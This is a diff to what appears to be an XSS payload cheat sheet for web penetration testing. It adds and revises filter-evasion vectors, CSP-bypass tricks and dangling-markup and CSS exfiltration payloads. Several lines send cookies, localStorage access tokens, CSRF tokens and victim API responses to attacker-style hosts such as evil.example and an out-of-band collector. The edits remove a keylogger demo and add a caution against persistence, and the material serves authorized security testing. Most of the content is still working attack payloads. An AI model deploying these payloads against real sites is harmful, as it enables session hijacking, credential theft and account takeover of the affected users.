@@ -41,8 +41,8 @@ How it reflects decides the breakout:
 <keygen autofocus onfocus=alert(1)>             <!-- legacy -->
 <iframe src=javascript:alert(1)>
 <iframe srcdoc="&lt;svg onload=alert(1)&gt;"></iframe>
-<object data=javascript:alert(1)>
-<embed src=javascript:alert(1)>
+<object data=javascript:alert(1)>                <!-- historical: unreliable in current browsers -->
+<embed src=javascript:alert(1)>                  <!-- historical: plugin-era vector -->
 <form><button formaction=javascript:alert(1)>X   <!-- click-required -->
 <math><maction actiontype=statusline xlink:href=javascript:alert(1)>X</maction></math>
 ```
@@ -216,8 +216,13 @@ Use DOM Invader / the DOMino tooling to auto-discover clobbering gadgets in reus
 <div ng-app>{{constructor.constructor('alert(1)')()}}</div>
 <!-- missing base-uri → relative script hijack -->
 <base href="//evil.example/">
-<!-- missing object-src → plugin/data execution -->
+<!-- missing object-src: plugin-era route (Flash ended 2020). A data: document in <object> runs in an
+     opaque origin, not the target's, so it does not prove XSS. Keep for legacy targets only. -->
 <object data="data:text/html,<script>alert(1)</script>"></object>
+<!-- reused nonce on a cached page: copy it from the raw response (nonce attributes are hidden from DOM/CSS) -->
+<script nonce="REUSED_NONCE">alert(document.domain)</script>
+<!-- form-action missing (does not fall back to default-src) -> scriptless form exfil -->
+<form action="//<id>.oast.site/f"><button>Continue</button><textarea name=x>
 <!-- strict-dynamic: inject into an already-trusted script's input so trust propagates -->
 <!-- nonce reuse/predictability: copy the live nonce into your injected <script nonce=...> -->
 ```
@@ -233,8 +238,8 @@ new Image().src='//<id>.oast.site/c?'+encodeURIComponent(document.cookie);
 fetch('//<id>.oast.site/t?'+encodeURIComponent(localStorage.getItem('access_token')));
 // Anti-CSRF token exfil to enable a privileged action
 fetch('//<id>.oast.site/csrf?'+document.querySelector('[name=csrf]').value);
-// Keylogger PoC (demonstration, your account/page only)
-onkeypress=e=>new Image().src='//<id>.oast.site/k?'+e.key;
+// Read-only proof that you can read what the victim sees: page title + a fixed marker, no user input captured
+new Image().src='//<id>.oast.site/v?t='+encodeURIComponent(document.title)+'&m=gm0x';
 // Account takeover demo: change email on YOUR second account
 fetch('/api/account/email',{method:'POST',credentials:'include',
   headers:{'content-type':'application/json'},
@@ -242,19 +247,27 @@ fetch('/api/account/email',{method:'POST',credentials:'include',
 // Fetch & exfil same-origin secret page (SPA API as the victim)
 fetch('/api/me',{credentials:'include'}).then(r=>r.text()).then(t=>
   navigator.sendBeacon('//<id>.oast.site/x',t));
-// Service-worker / persistence (demo only, gate it): register a SW for same-origin persistence
+// Origin proof for the report: show the injected code runs in the target origin, then stop
+console.log('xss-proof', document.domain, location.pathname, Date.now());
 ```
+
+Do not capture keystrokes or install service workers or other persistence on a target, even as a demo: they
+collect real input or outlive the test. Describe that impact in the report instead.
 
 ## 14. Dangling-markup exfil (scripting fully blocked by CSP)
 
 ```html
-<!-- swallow page markup up to the next quote into a request to you -->
+<!-- swallow page markup up to the next quote into a request to you.
+     Chrome blocks resource URLs containing both a raw newline and "<" (PortSwigger Academy, dangling markup),
+     so this only works in Chrome when the swallowed text has no such pair; test per browser. -->
 <img src='//evil.example/log?x=
 <!-- when img-src is blocked, use a form/anchor that submits on interaction -->
 <form action='//evil.example/log'><input name=x value='
 <a href='//evil.example/log?x='>click</a>
 <!-- CSS-based exfil of attribute values (attribute selectors + background url) -->
 <style>input[value^=a]{background:url(//evil/a)}</style>
+<!-- nested-selector chunking used against login-link tokens (Heyes, "CSS: the bomb inside your inbox", 2026-08) -->
+<style>a[href^="https://target.example/login?token="]{&[href*="en=00000"]{background:url(//<id>.oast.site/?s=00000)}}</style>
 ```
 
 ## 15. Quiet confirmation (OPSEC)
